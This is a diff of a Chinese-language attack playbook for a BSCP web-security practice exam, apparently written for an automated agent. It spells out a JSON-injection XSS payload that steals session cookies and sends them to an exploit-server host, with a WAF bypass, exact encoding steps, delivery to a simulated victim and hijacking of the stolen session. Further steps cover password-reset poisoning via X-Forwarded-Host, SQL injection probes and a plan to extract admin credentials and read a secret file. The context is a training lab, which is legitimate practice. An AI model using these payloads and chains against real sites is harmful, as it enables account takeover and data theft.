@@ -32,21 +32,32 @@ description: BSCP 练习考场2（examapps）战斗手册。攻击面地图（�
 2. /login time-blind：固有 bcrypt 基线 1.84-2.67s 淹没任何注入时延，5 次武器校准零净延迟
 3. 注册面：24+ 路径变体 GET+POST 双 404、exploit server 托管表单 POST 向量死、dir-scan 6000 字典无命中——应用无注册端点
 4. administrator 重置：其邮箱不投递到 exploit server /email 客户端（4 次查收全空）
-5. 陌生地址重置：通用响应且无投递（防枚举）
-6. /email-client 是 404，真路径是 /email
+5. 陌生地址重置：通用响应且无投递（防枚举）；/email-client 是 404，真路径是 /email
+6. **lab 首页 WAF**：`/?find=` 含字面 `fetch(` 即返 'Potentially dangerous search term'（400）——fetch 系载荷全灭，用 location= 外传结构（已实测放行）
+7. find 参数 SQLi：`' OR 1=1--` / `' UNION SELECT NULL--`（1-4 列）全零结果，勿再派
 
-## Stage 1 路线方法论（按优先级；验证结论以种子为准）
+## Stage 1 已验证直通链（第十六轮全链实测定稿——按序执行，每环勿改结构）
 
-**主控已验证原语（2026-11-30 实测，跨实例结构不变）**：
+**工具**：exploit-store（托管页，存后自动回读校验）/ exploit-deliver（投递给受害者，**必须带与 store 完全一致的 body，否则覆盖挂载页**）/ exploit-log（**只读** GET /log，victim_only=true 过滤 (Victim) UA）。
 
-1. **搜索端点真身 = `GET /search_results?find=<词>`**（JSON 返回，首页表单的 find 参数由 searchResults.js 原样转发）。**已验证 JSON 注入 XSS 原语**：searchTerm 值**不加任何转义**直接嵌进 JSON（`"` 原样通过），而客户端 JS 用 `eval('var searchResultsObj = ' + responseText)` 吃响应——载荷 `"};//<JS 代码>//` 即可在受害者 Chromium 的 eval 上下文执行任意脚本（证据：`find="};//testbreak` → 响应 `{"results":[],"searchTerm":""};//testbreak"}`）。偷会话载荷骨架：`"};//fetch('https://<exploit-server 域>/x/'+document.cookie);//`
-2. **find 参数的 SQLi 已被基本证伪**：经典布尔/UNION 载荷（`' OR 1=1--` / `' UNION SELECT NULL--` ×4 列 / users 表提取）全部 0 结果；唯一异常：裸 `'` 返回全量 10 帖（成因未明，勿围绕它铺链）
-3. **投递通道现状**：帖子页无评论表单（无存储 XSS 位）；XSS 原语需要投递链——候选是邮件链（见重置投毒），受害者只点邮件里的链接
+1. **构造 XSS 载荷**（已验证绕过 WAF 的唯一结构，勿用 fetch——`fetch(` 字面量触发 lab 首页 WAF 返回 'Potentially dangerous search term'）：
+   `XSS = "};location='https://<exploit-域>/x/'+document.cookie;//`
+   载荷进 URL 时全量百分号编码（`"`→%22、`}`→%7D、`;`→%3B、`+`→**%2B（漏编码即断链）**、`/`→%2F、`'`→%27）
+2. **托管重定向页**（exploit-store，response_file=/exploit）：
+   `body = <script>location='https://<lab-域>/?find=<URL 编码后的 XSS>'</script>`
+3. **先自测再投递**（自测纪律）：用 browser-visit 访问 `https://<lab-域>/?find=<编码后 XSS>`，然后 exploit-log 查自己的 session 是否落 `/x/`——落了才证明全链通，没落先查编码（%2B 是头号嫌疑）再投递
+4. **投递**（exploit-deliver，带同一 body）：受害者（Chromium，UA 含 `(Victim)`）约 1 分钟内访问 /exploit → 被重定向 → XSS 在 lab 域执行 → location 把受害者 session 带到 `/x/`。**2 分钟无访问就再投一次**（节律实测 1-10 分钟波动）
+5. **收赃**：exploit-log（filter=/x/ 或 victim_only=true）→ `GET /x/session=<受害者 session>`
+6. **会话导入 + Stage 1 判定**（第十六轮引擎自创、已实录）：收赃后用**同一个注入原语把会话装进自己的浏览器**——browser-action 依次 goto：`https://<lab-域>/?find=<URL 编码的 "};document.cookie='session=<赃物>';//>`（注意带前导引号破壳，分号为 ASCII）→ wait 1500ms → goto /my-account（200 且显示 username = Stage 1 达成，同时记下受害者用户名）→ goto /admin_panel（401=受害者非 administrator；200=直接进 Stage 2）
+7. **Stage 2 侦察**：同一导入会话下 goto /filtered_search（认证后唯一新增攻击面）——抓参数名与回显结构，找提权向量
 
-**待验证路线（单发验证后再铺链）**：
+**历史教训（第十六轮实录，勿再踩）**：表单 POST 读日志/投递都会重存 responseFile——读日志只走 exploit-log 的 GET /log；浏览器表单提交加不了自定义请求头（X-Forwarded-Host 类投毒必须走 httpx 工具手工构造 POST）。
 
-- **密码重置投毒**：POST /forgotpassword（csrf+username）带头 `X-Forwarded-Host: <exploit-server 域>` → 重置链接域名被改写指向 exploit server → 受害者点链接 → token 进 Access log → 提取 token → 在 lab 域用 token 重置受害者密码 → 登录 = Stage 1。注意：受害者邮箱不落在 /email 客户端（administrator 已证不投递），但**点击行为本身**会把 token 送进我们控制的 Access log——投毒的价值在点击不在收件
-- **XSS + 投毒组合**：投毒链接若不便直接拿 token，可让 exploit server 托管一页（responseFile=/exploit）重定向到 `https://lab/?find=<XSS 载荷>` → 受害者 Chromium 触发 XSS → 会话上 exploit server → 冒充受害者访问 /my-account = Stage 1
+## Stage 2 → 3 接续
+
+- Stage 1 的 session 先探 /admin_panel（401=受害者非 administrator，200=直接进 Stage 2）
+- /filtered_search（认证后唯一新增攻击面）是提权向量首选：抓参数名 → 布尔差分 → UNION 提 administrator 凭据（表/列名按 hints 可猜：users/username/password）
+- Stage 3：管理面板找文件读取类功能（预览/下载 path 参数，或删除用户弹文件对话框）读 /home/carlos/secret，原文词面提交 POST /submitSolution（body: answer=<内容>），禁模板改写
 
 ## Stage 2 → 3 接续
 
